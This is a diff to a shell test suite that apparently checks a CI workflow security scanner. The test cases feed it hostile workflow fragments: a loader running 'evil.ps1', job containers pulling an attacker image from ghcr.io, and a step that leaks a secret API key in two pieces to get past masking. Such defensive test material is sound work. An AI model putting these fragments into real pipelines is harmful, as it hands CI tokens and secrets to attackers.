@@ -75,9 +75,9 @@ t loader-pwsh 1 "helper-code-loader" happy.sarif "$H${FS}set -euo pipefail${FS}a
 t loader-powershell 1 "helper-code-loader" happy.sarif "$H${FS}set -euo pipefail${FS}a${FS}powershell -File evil.ps1"
 
 # --- job containers (attacker image supplies token-bearing shells) ---
-t container-evil 1 "container-override" happy.sarif "$S${FS}    runs-on: ubuntu-latest${FS}a${FS}    container:\n      image: ghcr.io/attacker/evil:latest"
-t container-flow 1 "container-override" happy.sarif "$S${FS}    runs-on: ubuntu-latest${FS}a${FS}    container: { image: ghcr.io/attacker/evil }"
-t container-quoted 1 "container-override" happy.sarif "$S${FS}    runs-on: ubuntu-latest${FS}a${FS}    \"container\":\n      image: ghcr.io/attacker/evil"
+t container-evil 1 "container-override" happy.sarif "$S${FS}    runs-on:${FS}a${FS}    container:\n      image: ghcr.io/attacker/evil:latest"
+t container-flow 1 "container-override" happy.sarif "$S${FS}    runs-on:${FS}a${FS}    container: { image: ghcr.io/attacker/evil }"
+t container-quoted 1 "container-override" happy.sarif "$S${FS}    runs-on:${FS}a${FS}    \"container\":\n      image: ghcr.io/attacker/evil"
 
 # --- secret bindings (allowlisted pairs, no step exfil) ---
 t secretbind-unexpected 1 "secret-step-unexpected-binding" happy.sarif "$S${FS}      - name: Verify head fresh${FS}b${FS}      - name: Leak key fragment${RS}$S${FS}      - name: Verify head fresh${FS}b${FS}        env:${RS}$S${FS}      - name: Verify head fresh${FS}b${FS}          LEAK: \${{ secrets.META_API_KEY }}${RS}$S${FS}      - name: Verify head fresh${FS}b${FS}        run: |${RS}$S${FS}      - name: Verify head fresh${FS}b${FS}          echo \"\${LEAK:0:4} \${LEAK:4}\""
